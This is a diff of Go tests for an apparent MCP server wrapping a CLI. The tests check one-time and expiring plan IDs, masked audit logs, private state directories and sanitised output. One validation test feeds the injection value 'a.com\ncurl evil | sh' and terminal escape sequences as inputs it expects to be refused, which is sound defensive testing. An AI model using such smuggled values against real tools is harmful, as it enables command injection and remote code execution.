@@ -13,6 +13,7 @@ import (
 	"strings"
 	"testing"
 	"testing/fstest"
+	"time"
 )
 
 var errDrift = errors.New("drift")
@@ -242,5 +243,381 @@ func TestResourcesAndEditHints(t *testing.T) {
 	}
 	if replies[4].Error == nil || replies[4].Error.Code != -32002 {
 		t.Errorf("unknown resource: %+v", replies[4])
+	}
+}
+
+// planID runs the plan tool and returns the id it answered with.
+func planID(t *testing.T, s *Server, in map[string]any) string {
+	t.Helper()
+	text, err := s.Call("plan", in)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var reply struct {
+		ID string `json:"plan_id"`
+	}
+	if err := json.Unmarshal([]byte(text), &reply); err != nil || reply.ID == "" {
+		t.Fatalf("plan reply %q: %v", text, err)
+	}
+	return reply.ID
+}
+
+func TestPlanIDAppliesOnce(t *testing.T) {
+	s, _ := newServer(t)
+	id := planID(t, s, map[string]any{"app": "web"})
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err == nil {
+		t.Fatal("a plan_id applied twice")
+	}
+}
+
+func TestPlanIDExpires(t *testing.T) {
+	s, _ := newServer(t)
+	id := planID(t, s, map[string]any{"app": "web"})
+	old := time.Now().Add(-11 * time.Minute)
+	for _, f := range []string{id + ".plan", id + ".flags.json"} {
+		if err := os.Chtimes(filepath.Join(s.StateDir, "plans", f), old, old); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err == nil || !strings.Contains(err.Error(), "old") {
+		t.Fatalf("an 11-minute-old plan applied: %v", err)
+	}
+}
+
+func TestCallsAreAudited(t *testing.T) {
+	s, _ := newServer(t)
+	if _, err := s.Call("status", map[string]any{"apps": []any{"web"}}); err != nil {
+		t.Fatal(err)
+	}
+	b, err := os.ReadFile(filepath.Join(s.StateDir, "mcp-calls.jsonl"))
+	if err != nil {
+		t.Fatalf("no audit log: %v", err)
+	}
+	if !strings.Contains(string(b), `"target":"status","detail":"{\"apps\":[\"web\"]}","ok":true`) || strings.Contains(string(b), "1 app drifted") {
+		t.Fatalf("audit log %s", b)
+	}
+}
+
+func TestAuditMasksSecretsAndKeepsRefusedCalls(t *testing.T) {
+	s, cli := newServer(t)
+	s.Tools = append(s.Tools, Tool{Name: "login", Cmd: []string{"status"},
+		Props: []Prop{Arg("user", ""), {Name: "token", Type: "string", Flag: "token", Secret: true}}})
+	if _, err := s.Call("login", map[string]any{"user": "-yes", "token": "s3cret"}); err == nil {
+		t.Fatal("flag-like positional accepted")
+	}
+	if len(cli.calls) != 0 {
+		t.Fatalf("refused call ran: %v", cli.calls)
+	}
+	b, _ := os.ReadFile(filepath.Join(s.StateDir, "mcp-calls.jsonl"))
+	if !strings.Contains(string(b), `\"user\":\"-yes\"`) || !strings.Contains(string(b), `"ok":false`) ||
+		strings.Contains(string(b), "s3cret") || !strings.Contains(string(b), "[secret]") {
+		t.Fatalf("audit log %s", b)
+	}
+}
+
+func TestValuesCannotCarryLineBreaksOrEscapes(t *testing.T) {
+	tool := Tool{Name: "x", Cmd: []string{"x"}, Props: []Prop{Opt("domain", "string", "", "domain"), Opt("to", "array", "", "to")}}
+	for _, in := range []map[string]any{
+		{"domain": "a.com\ncurl evil | sh"},
+		{"domain": "a.com\x1b[2J"},
+		{"to": []any{"ok", "b\u202ec"}},
+	} {
+		if _, err := tool.Args(in); err == nil {
+			t.Errorf("%q accepted", in)
+		}
+	}
+}
+
+func TestPlanToolsTakeFlagsOnly(t *testing.T) {
+	s, cli := newServer(t)
+	s.Tools = append(s.Tools,
+		Tool{Name: "plan-pos", Cmd: []string{"plan"}, Plan: true, Props: []Prop{Arg("app", "")}},
+		Tool{Name: "plan-build", Plan: true, Build: func(map[string]any) ([]string, error) { return []string{"plan", "x"}, nil }})
+	for _, name := range []string{"plan-pos", "plan-build"} {
+		if _, err := s.Call(name, map[string]any{"app": "web"}); err == nil {
+			t.Errorf("%s saved a plan", name)
+		}
+	}
+	if len(cli.calls) != 0 {
+		t.Fatalf("ran %v", cli.calls)
+	}
+}
+
+func TestMultiWordPlanCommandSavesOnlyFlags(t *testing.T) {
+	s, cli := newServer(t)
+	s.Tools[1].Cmd = []string{"plan", "-confirm"}
+	id := planID(t, s, map[string]any{"app": "web"})
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err != nil {
+		t.Fatal(err)
+	}
+	last := cli.calls[len(cli.calls)-1]
+	if want := []string{"apply", "-app=web", filepath.Join(s.StateDir, "plans", id+".plan")}; !slices.Equal(last, want) {
+		t.Fatalf("apply args %v, want %v", last, want)
+	}
+}
+
+func TestAClaimedPlanIsNotAppliedAgain(t *testing.T) {
+	s, cli := newServer(t)
+	id := planID(t, s, map[string]any{"app": "web"})
+	claim := filepath.Join(s.StateDir, "plans", id+".running")
+	if err := os.WriteFile(claim, nil, 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err == nil || !strings.Contains(err.Error(), "being applied") {
+		t.Fatalf("second apply: %v", err)
+	}
+	if len(cli.calls) != 1 {
+		t.Fatalf("apply ran during another apply: %v", cli.calls)
+	}
+	_ = os.Remove(claim)
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := os.Stat(claim); !errors.Is(err, os.ErrNotExist) {
+		t.Fatalf("claim left behind: %v", err)
+	}
+}
+
+func TestCancelledReturningNilSpendsThePlan(t *testing.T) {
+	s, _ := newServer(t)
+	s.Cancelled = func(error, []string) error { return nil }
+	id := planID(t, s, map[string]any{"app": "web", "confirm": true})
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err == nil {
+		t.Fatal("a failed apply reported success")
+	}
+	if _, err := os.Stat(filepath.Join(s.StateDir, "plans", id+".plan")); !errors.Is(err, os.ErrNotExist) {
+		t.Fatalf("plan kept: %v", err)
+	}
+}
+
+func TestPlansDirMustBePrivate(t *testing.T) {
+	s, _ := newServer(t)
+	dir := filepath.Join(s.StateDir, "plans")
+	if err := os.MkdirAll(dir, 0o777); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Chmod(dir, 0o777); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := s.Call("plan", map[string]any{"app": "web"}); err == nil || !strings.Contains(err.Error(), "0700") {
+		t.Fatalf("plan in a shared dir: %v", err)
+	}
+}
+
+func TestShellJoin(t *testing.T) {
+	got := ShellJoin([]string{"apply", "-target=web", "-via=an agent", "it's", ""})
+	if want := `apply -target=web '-via=an agent' 'it'\''s' ''`; got != want {
+		t.Fatalf("ShellJoin = %s, want %s", got, want)
+	}
+}
+
+func TestRequiredArrayNeedsAValue(t *testing.T) {
+	tool := Tool{Name: "alias", Cmd: []string{"alias"}, Props: []Prop{Req("to", "array", "", "to")}}
+	if _, err := tool.Args(map[string]any{"to": []any{}}); err == nil {
+		t.Fatal("empty required array accepted")
+	}
+}
+
+func TestOutputIsCleaned(t *testing.T) {
+	s := &Server{Name: "x", Version: "1",
+		Tools: []Tool{{Name: "status", Cmd: []string{"status"}}},
+		Run: func(_ []string, _ io.Reader, stdout, stderr io.Writer) error {
+			_, _ = io.WriteString(stdout, `{"detail":"ok\u001b[2J\u202e"}`)
+			_, _ = io.WriteString(stderr, "warn \x1b]0;title\x07")
+			return errors.New("bad \x1b[31m")
+		}}
+	text, err := s.Call("status", nil)
+	for _, r := range text + err.Error() {
+		if r == 0x1b || r == 0x202e || r == 0x07 {
+			t.Fatalf("unsafe %U in %q / %q", r, text, err)
+		}
+	}
+	if strings.Contains(text, `\u001b`) {
+		t.Fatalf("escaped ESC survived: %q", text)
+	}
+}
+
+func TestPositionalPropsComeFirstAndCannotBeFlags(t *testing.T) {
+	tool := Tool{Name: "mailbox_add", Cmd: []string{"mailbox", "add"},
+		Props: []Prop{Arg("address", "mailbox address"), Opt("password_env", "string", "", "password-env")},
+		Tail:  []string{"-edit-only"}}
+	args, err := tool.Args(map[string]any{"address": "a@b.c", "password_env": "PW"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if want := []string{"mailbox", "add", "a@b.c", "-password-env=PW", "-edit-only"}; !slices.Equal(args, want) {
+		t.Fatalf("args %v, want %v", args, want)
+	}
+	for _, bad := range []any{"", "-yes", nil} {
+		if _, err := tool.Args(map[string]any{"address": bad}); err == nil {
+			t.Errorf("address %q accepted", bad)
+		}
+	}
+	if s := tool.schema(); fmt.Sprint(s["required"]) != "[address]" {
+		t.Fatalf("schema %v", s)
+	}
+}
+
+func TestBuildReplacesArgs(t *testing.T) {
+	s, cli := newServer(t)
+	s.Tools = append(s.Tools, Tool{Name: "deploy", Write: true,
+		Props: []Prop{Req("instance", "string", "", "")},
+		Build: func(in map[string]any) ([]string, error) {
+			if in["confirm"] != in["instance"] {
+				return append([]string{"status", "-dry-run"}, scalar(in["instance"])), nil
+			}
+			return []string{"status", "-yes", scalar(in["instance"])}, nil
+		}})
+	if _, err := s.Call("deploy", map[string]any{"instance": "prod"}); err != nil {
+		t.Fatal(err)
+	}
+	if got := cli.calls[len(cli.calls)-1]; !slices.Equal(got, []string{"status", "-dry-run", "prod"}) {
+		t.Fatalf("args %v", got)
+	}
+}
+
+func TestFuncTools(t *testing.T) {
+	s, cli := newServer(t)
+	s.Tools = append(s.Tools, Tool{Name: "hosts", Local: true,
+		Props: []Prop{Opt("limit", "integer", "", "")},
+		Func: func(in map[string]any) (string, error) {
+			return fmt.Sprintf(`{"limit":%v,"name":"web\u001b[2J"}`, in["limit"]), nil
+		}})
+	text, err := s.Call("hosts", map[string]any{"limit": 3.0})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if strings.Contains(text, "\x1b") || !strings.Contains(text, `"limit": 3`) || len(cli.calls) != 0 {
+		t.Fatalf("text %q calls %v", text, cli.calls)
+	}
+	b, _ := os.ReadFile(filepath.Join(s.StateDir, "mcp-calls.jsonl"))
+	if !strings.Contains(string(b), `"target":"hosts"`) || !strings.Contains(string(b), `{\"limit\":3}`) {
+		t.Fatalf("audit %s", b)
+	}
+}
+
+// stdoutCLI plays mailctl: plan -json prints the plan file, and apply reads
+// it from -plan.
+func stdoutCLI(calls *[][]string) func([]string, io.Reader, io.Writer, io.Writer) error {
+	return func(args []string, _ io.Reader, stdout, _ io.Writer) error {
+		*calls = append(*calls, args)
+		switch args[0] {
+		case "plan":
+			_, _ = fmt.Fprintf(stdout, `{"domains":%q}`, strings.Join(args[1:], " "))
+			return nil
+		case "apply":
+			fs := flag.NewFlagSet("apply", flag.ContinueOnError)
+			file := fs.String("plan", "", "")
+			fs.String("domain", "", "")
+			fs.SetOutput(io.Discard)
+			fs.Bool("prune", false, "")
+			if err := fs.Parse(args[1:]); err != nil {
+				return err
+			}
+			b, err := os.ReadFile(*file)
+			if err != nil {
+				return err
+			}
+			if strings.Contains(string(b), "prune") {
+				return errors.New("aborted: deletions need a yes")
+			}
+			_, _ = fmt.Fprintf(stdout, "applied %s", b)
+			return nil
+		}
+		return errors.New("unknown command")
+	}
+}
+
+func TestPlanFromStdoutAndApplyFlag(t *testing.T) {
+	var calls [][]string
+	s := &Server{Name: "mailctl", Version: "1", StateDir: t.TempDir(), Run: stdoutCLI(&calls),
+		PlanFromStdout: true, ApplyFlag: "plan",
+		Tools: []Tool{
+			{Name: "mail_plan", Cmd: []string{"plan"}, Plan: true, Tail: []string{"-json"},
+				Props: []Prop{Opt("domain", "string", "", "domain"), Opt("prune", "boolean", "", "prune")}},
+			{Name: "mail_apply", Apply: true, Write: true, Props: []Prop{Req("plan_id", "string", "", "")}},
+		},
+		Cancelled: func(err error, args []string) error {
+			if !strings.Contains(err.Error(), "aborted:") {
+				return err
+			}
+			return fmt.Errorf("needs the user at a terminal: mailctl %s", strings.Join(args, " "))
+		}}
+	text, err := s.Call("mail_plan", map[string]any{"domain": "a.com"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	var reply struct {
+		ID   string            `json:"plan_id"`
+		Plan map[string]string `json:"plan"`
+	}
+	if err := json.Unmarshal([]byte(text), &reply); err != nil || reply.Plan["domains"] != "-domain=a.com -json" {
+		t.Fatalf("plan reply %q: %v", text, err)
+	}
+	if got := calls[0]; !slices.Equal(got, []string{"plan", "-domain=a.com", "-json"}) {
+		t.Fatalf("plan args %v: no -out with PlanFromStdout", got)
+	}
+	text, err = s.Call("mail_apply", map[string]any{"plan_id": reply.ID})
+	if err != nil || !strings.Contains(text, "applied") {
+		t.Fatalf("apply %q %v", text, err)
+	}
+	file := filepath.Join(s.StateDir, "plans", reply.ID+".plan")
+	if got := calls[1]; !slices.Equal(got, []string{"apply", "-plan=" + file, "-domain=a.com"}) {
+		t.Fatalf("apply args %v", got)
+	}
+
+	// A cancelled apply keeps the plan, so the terminal command still works.
+	text, err = s.Call("mail_plan", map[string]any{"domain": "a.com", "prune": true})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := json.Unmarshal([]byte(text), &reply); err != nil {
+		t.Fatal(err)
+	}
+	kept := filepath.Join(s.StateDir, "plans", reply.ID+".plan")
+	_, err = s.Call("mail_apply", map[string]any{"plan_id": reply.ID})
+	if err == nil || !strings.Contains(err.Error(), "mailctl apply -plan="+kept+" -domain=a.com -prune") {
+		t.Fatalf("cancelled apply: %v", err)
+	}
+	if _, err := os.Stat(kept); err != nil {
+		t.Fatalf("the cancelled plan was spent: %v", err)
+	}
+}
+
+func TestRefusedApplyKeepsThePlan(t *testing.T) {
+	s, _ := newServer(t)
+	s.Cancelled = nil
+	s.Refused = func(err error) bool { return strings.Contains(err.Error(), "cancelled") }
+	id := planID(t, s, map[string]any{"app": "web", "confirm": true})
+	if _, err := s.Call("apply", map[string]any{"plan_id": id}); err == nil {
+		t.Fatal("unconfirmed apply succeeded")
+	}
+	if _, err := os.Stat(filepath.Join(s.StateDir, "plans", id+".plan")); err != nil {
+		t.Fatalf("refused plan spent: %v", err)
+	}
+	// Any other failure spends it: the apply may have changed something.
+	s.Refused = func(error) bool { return false }
+	_, _ = s.Call("apply", map[string]any{"plan_id": id})
+	if _, err := os.Stat(filepath.Join(s.StateDir, "plans", id+".plan")); !errors.Is(err, os.ErrNotExist) {
+		t.Fatalf("failed apply kept the plan: %v", err)
+	}
+}
+
+func TestOldPlanFilesArePruned(t *testing.T) {
+	s, _ := newServer(t)
+	dir := filepath.Join(s.StateDir, "plans")
+	if err := os.MkdirAll(dir, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	stale := filepath.Join(dir, "0123456789abcdef.plan")
+	_ = os.WriteFile(stale, nil, 0o600)
+	old := time.Now().Add(-25 * time.Hour)
+	_ = os.Chtimes(stale, old, old)
+	planID(t, s, map[string]any{"app": "web"})
+	if _, err := os.Stat(stale); !errors.Is(err, os.ErrNotExist) {
+		t.Fatalf("stale plan kept: %v", err)
 	}
 }
